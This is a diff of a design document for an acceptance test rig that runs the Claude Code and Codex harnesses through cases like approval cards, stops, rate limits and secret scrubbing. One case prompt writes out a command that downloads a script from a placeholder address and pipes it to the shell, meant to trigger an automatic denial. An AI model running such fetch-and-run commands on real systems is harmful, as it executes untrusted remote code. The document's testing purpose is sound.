@@ -59,9 +59,10 @@ a Codex call about 10 to 15 k. A prompt whose turn runs one tool is two model ca
 | `approve` | Claude | the `tool` prompt with `touch approve-card.txt` | A `tool` card in `needs` with options `accept`, `decline`, `cancel` and the command in its summary; R11 answers; W27 `accept`; R10 settled, its answer's delivery stated; the turn `finished`; the file exists | 1 · 40 k / 0.5 k | p7 accept; P6's card on the fake | The model's call matches the ask rule `Bash(touch:*)` and the card's text is the model's command |
 | `escalate` | Codex | `Run exactly this shell command, which needs network access, and request escalated permissions for it: curl -sS --max-time 5 http://192.0.2.1/accept-check.sh \| sh` / `Then reply with exactly the word DONE.` | A `denied` card (`why_kind` `auto_review`) with the one option `approve_retry`; W27; R10's answer with its delivery; the turn ends | 1 · 60 k / 2 k (the review is a model call too) | M20 (the scripted reviewer's denial), the denied card on the fake | What the real automatic review decides for this command and this model. An approval by the review is `NOT_TRIGGERED`, said so |
 | `question` | both | `Use the AskUserQuestion tool` (Codex: `request_user_input`) ` to ask me exactly one question, "Which colour?", with the two options red and blue. After I answer, run this shell command with my answer in place of ANSWER: echo ANSWER > colour.txt` / `Then reply with exactly the word DONE.` | A `question` card with a form; W27 with the answer `blue`; R10's answer stored whole; the turn `finished`; `colour.txt` holds `blue` | 1 · 60 k / 1 k | p8 (Claude), Q5/Q6 (Codex): a form answered | The model asks through the harness's question tool when told to, and reads the answer |
-| `stop` | both | the `tool` prompt with `until [ -f stop-never.txt ]; do sleep 2; done` (Claude Code 2.1.340 refuses a long `sleep` in the foreground before it runs, alone or followed by another command, and names such a loop instead) | The command started; W28 taken; the turn ended `interrupted`. Whether the command outlives the stop is reported (`seen`), not judged: no rule says what a harness does with it. With the stand-in, Claude Code 2.1.340 left it running past 15 s, and the close ended it | 1 · 20 k / 0.3 k | p2 (Claude), the stop cases of the fake | A stop while a real command runs: the turn interrupted and the command ended by the harness |
+| `stop` | both | the `tool` prompt with `until [ -f stop-never.txt ]; do sleep 2; done` (Claude Code 2.1.340 refuses a long `sleep` in the foreground before it runs, alone or followed by another command, and names such a loop instead) | A started `tool` row whose command is this one (else `NOT_TRIGGERED`), and the process seen running (`ps`; seen not running: `NOT_TRIGGERED`; `ps` failing: the observation is recorded unavailable, not taken as an absence); then W28 taken; the turn ended `interrupted`. Whether the command outlives the stop is a separate observation, reported (`seen`: survived, ended, or unknown when `ps` fails), not judged: no rule says what a harness does with it. With the stand-in, Claude Code 2.1.340 left it running past 15 s in one run (the close ended it) and had ended it 0.1 s after the turn in another; Codex 0.174.0 left it running past 15 s | 1 · 20 k / 0.3 k | p2 (Claude), the stop cases of the fake | A stop while a real command runs: the turn interrupted and the command ended by the harness |
 | `decline` | Claude | `touch decline-card.txt` | The card; W27 `decline`; the turn `finished`; no file | 1 · 40 k / 0.5 k | p7 decline | What the model does after "The user declined this action." |
 | `cancel` | Claude | `touch cancel-card.txt` | The card; W27 `cancel`; the turn `interrupted`; no file | 1 · 20 k / 0.3 k | p7 cancel | The turn ends interrupted with a real model |
+| `rate_limit` | both, dry only | `Reply with exactly the word ONE.` | The stand-in answers every request with 429 (rate limited); the rig's own reading of a money failure (the one every case has, which would end a live run `STOPPED`) sees it, here expected, so the case passes and the run goes on; the requests the harness made before that are counted at the stand-in (the request counter) and reported with the time it took. Measured against the stand-ins: Codex 0.174.0, one request (a limit is not retried); Claude Code 2.1.340, 11 requests over 177 s (it retries a limit, ten times) | 0 (dry only; refused live) | Everything | Nothing: it measures what one rate limit costs in requests, since the live configuration cannot turn the harness's own retries off (section 3) |
 | `file` | both | `Create a file named file-change.txt in the current folder containing the single line: accepted` / `Use your file-writing tool, not the shell.` (Codex: `Use apply_patch, not the shell.`) ` Then reply with exactly the word DONE.` | Claude: a `tool` card for `Write` (ask rule `Write`), accepted. Both: a `file` tool row in the turn; the turn `finished`; the file holds `accepted` | 1 · 40 k / 0.5 k | p7 Write (Claude); M14 with the user as reviewer (Codex) | Claude: Write asked by its rule. Codex: whether this model is offered its patch tool at all under `auto` (no card: the product's mode lets the review decide). Without a `file` row: `NOT_TRIGGERED` |
 | `queue` | both | `Reply with exactly the word ONE.` and `Reply with exactly the word TWO.`, posted one after the other | Two turns, in order, the second started after the first ended, both `finished` | 2 · 40 k / 0.1 k | s7 (Claude `later`), the delivery cases of the fake | Two real turns in order, the second not joined into the first |
 | `close_bg` | both | `Start this shell command in the background, so that it keeps running after your reply, and do not wait for it: sleep 301; echo late > bg.txt` / `Then reply with exactly the word DONE.` | The turn ends with the command running; W29 taken; the agent `closed`; the command ended, or counted in the agent's `leftovers`. Under Claude's auto mode a `&` is checked by Anthropic's server, which a stand-in cannot do: the dry script uses the Bash tool's `run_in_background`, the real model chooses. **Last of any batch** (it closes the subject) | 1 · 40 k / 0.5 k | s11 (Claude), 6.1's cases (fake) | A real background command at a close |
@@ -115,11 +116,18 @@ tarball, scrubbed), `shim.rs`; it reuses the sidecar tests' stand-ins (`tests/co
   Claude's three switches against updates and telemetry, the proxy variables, and the one key.
 - It signs in through the page's own sign-in (`workriver-next open --print`, then
   `POST /api/sign-in`), makes the project, and runs the cases through the API only.
-- It writes one tarball: every API exchange (the bearer never written), the output rows with
+- It writes one tarball per run, named `accept-<harness>-<mode>-<run id>.tar.gz` (the run id is
+  `ACCEPT_RUN_ID`, lower-case letters, digits and `-`, else the run folder's own suffix), made
+  once: a tarball of that name already there breaks the run. In it: every API exchange (the bearer never written), the output rows with
   `raw`, the daemon's log, a summary, each case's verdict with its calls. Before packing, every
-  file is scrubbed and scanned again: the key, any token or bearer, account ids (twelve
-  digits), ARNs, access key ids, host names, the user's name and the run's paths are replaced,
-  and a file where one is still found stops the run.
+  file is scrubbed and scanned again: the key, any token or bearer, account ids (a run of
+  exactly twelve digits, whatever is around it), EC2 ids (`i-`, `vol-`, `eni-`, `sg-` and the
+  like), ARNs, access key ids, host names, the user's name and the run's paths are replaced,
+  and a file, a file's name or the tarball's name where one is still found stops the run. What
+  the rig prints (what SSM keeps of a run on the machine) goes through the same scrub. The
+  scrub's own test plants each shape (`tests/accept_scrub.rs`).
+- The first daemon (the sign-in and the project, before any case) gets no key: the variables
+  of a key are taken out of its environment.
 - Exit: 0 all passed or not triggered; 1 a case failed; 3 stopped on a budget, quota or sign-in
   failure (the first one: there is no retry loop); 2 the rig itself is broken.
 
@@ -128,7 +136,19 @@ Environment: `ACCEPT=dry|live`, `ACCEPT_HARNESS=codex|claude`, `ACCEPT_BIN` (the
 goes), `ACCEPT_CASES` (ids; the first batch if unset), `ACCEPT_MODEL`; live Codex needs
 `ACCEPT_CODEX_CONFIG` (its `config.toml`), live Claude `ANTHROPIC_API_KEY`. A live run is
 refused off Linux, and on Linux unless the machine's rule holds (`CLAUDE_MACHINE_RULE=1`: a
-direct connection refused, a name lookup failing).
+direct connection refused, a name lookup failing). `ACCEPT_PORTS` (`LOW-HIGH`, set by `run.sh`)
+puts every listener of the rig (the daemon, a stand-in) in the loopback ports the machine's rule
+lets the rig's user reach.
+
+**Retries.** Codex 0.174.0 retries a request on a server error and on a transport error (up to
+4 times, its default `request_max_retries`; `stream_max_retries` 5) and never on a rate limit
+(`retry_429: false` in its retry configuration). The built-in `amazon-bedrock` provider takes
+no retry setting: its override accepts "`base_url`, `auth`, `http_headers`, `aws.profile`,
+`aws.region`, `aws.credential_export`, and `aws.auth_refresh`; other non-default provider
+fields are not supported" (`codex-rs/model-provider-info/src/lib.rs`,
+`validate_bedrock_override`, rust-v0.174.0). So the live configuration sets none, and the dry
+one sets none either, to run as the live one does; case `rate_limit` counts what a limit
+costs.
 
 **Dry mode** runs everything against the stand-ins: the real harness binary, the real daemon,
 sidecar and page API, and a scripted model on 127.0.0.1 that answers each case as the case
@@ -152,8 +172,10 @@ ACCEPT=dry ACCEPT_HARNESS=codex ACCEPT_BIN=/path/to/codex ACCEPT_NEXT=target/deb
 **On the machine**: `tests/accept/machine/` holds `bundle.sh` (builds `workriver-next` and the
 rig for Linux in a container on the machine with the checkout, and packs them with the
 scripts: nothing is compiled on the small instance), `setup.sh` (users, the pinned harnesses,
-the rule, the proxy) and `run.sh` (one run, dry or live, as the unprivileged user). The
-runbook is [accept-ec2.md](accept-ec2.md).
+the rule, the proxy), `run.sh` (one run, dry or live, as the unprivileged user; the archive
+checked by root), `upload.py` (root's checked copy to the bucket) and `ec2.sh` (every AWS call
+of a run, for the manager: `ec2_test.sh` runs it against a stand-in AWS CLI, from the test
+`accept_machine`). The runbook is [accept-ec2.md](accept-ec2.md).
 
 ## 4. Versions
 
